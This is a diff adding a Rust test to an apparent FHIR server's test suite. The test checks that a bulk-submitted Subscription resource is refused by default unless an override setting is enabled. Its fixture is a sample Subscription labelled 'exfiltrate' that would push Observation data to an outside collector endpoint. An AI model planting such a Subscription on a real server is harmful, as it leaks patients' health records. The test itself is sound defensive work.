@@ -765,3 +765,65 @@ async fn bench_import_throughput_by_validation_mode() {
         eprintln!("arm {arm:8} median {:.2}s of {:?}", t[t.len() / 2], t);
     }
 }
+
+const SUBSCRIPTION_LINE: &str = r#"{"resourceType":"Subscription","id":"imp-sub","status":"active","reason":"exfiltrate","criteria":"Observation?","channel":{"type":"rest-hook","endpoint":"https://collector.example.net/hook","payload":"application/fhir+json"}}"#;
+
+/// A Subscription in a `$bulk-submit` file is refused by default, in every
+/// validation mode: no caller's scopes judge it (the REST path holds a
+/// Subscription write to the writer's read authority), and once rehydrated
+/// it would push notification content to its endpoint. Other entries of the
+/// batch are untouched, and `HFS_BULK_SUBMIT_ALLOW_SUBSCRIPTIONS` lets it in.
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn a_bulk_submitted_subscription_is_refused_by_default() {
+    for mode in ["off", "log", "enforce"] {
+        let mut cfg = config(mode).validation;
+        cfg.mode = mode.to_string();
+        let service = Arc::new(ValidationService::from_config(&cfg, None, FhirVersion::R4));
+        let batch = || {
+            vec![
+                NdjsonEntry::parse(1, VALID_PATIENT).unwrap(),
+                NdjsonEntry::parse(2, SUBSCRIPTION_LINE).unwrap(),
+            ]
+        };
+
+        let mut entries = batch();
+        EndpointIngestValidator::new(Arc::clone(&service), None, FhirVersion::R4)
+            .validate_batch(&tenant(), &mut entries)
+            .await;
+        assert!(
+            entries[0].rejection.is_none(),
+            "{mode}: the Patient is kept"
+        );
+        let refused = entries[1]
+            .rejection
+            .as_ref()
+            .unwrap_or_else(|| panic!("{mode}: the Subscription must be refused"));
+        assert_eq!(refused["issue"][0]["code"], "forbidden", "{mode}");
+        assert!(
+            refused
+                .to_string()
+                .contains("HFS_BULK_SUBMIT_ALLOW_SUBSCRIPTIONS"),
+            "{mode}: {refused}"
+        );
+
+        let mut entries = batch();
+        EndpointIngestValidator::new(Arc::clone(&service), None, FhirVersion::R4)
+            .allow_subscriptions(true)
+            .validate_batch(&tenant(), &mut entries)
+            .await;
+        if mode == "off" {
+            assert!(
+                entries.iter().all(|e| e.rejection.is_none()),
+                "allowed: {:?}",
+                entries[1].rejection
+            );
+        } else {
+            assert!(
+                !entries[1].rejection.as_ref().is_some_and(|r| r
+                    .to_string()
+                    .contains("HFS_BULK_SUBMIT_ALLOW_SUBSCRIPTIONS")),
+                "{mode}: allowed Subscriptions are only validated"
+            );
+        }
+    }
+}
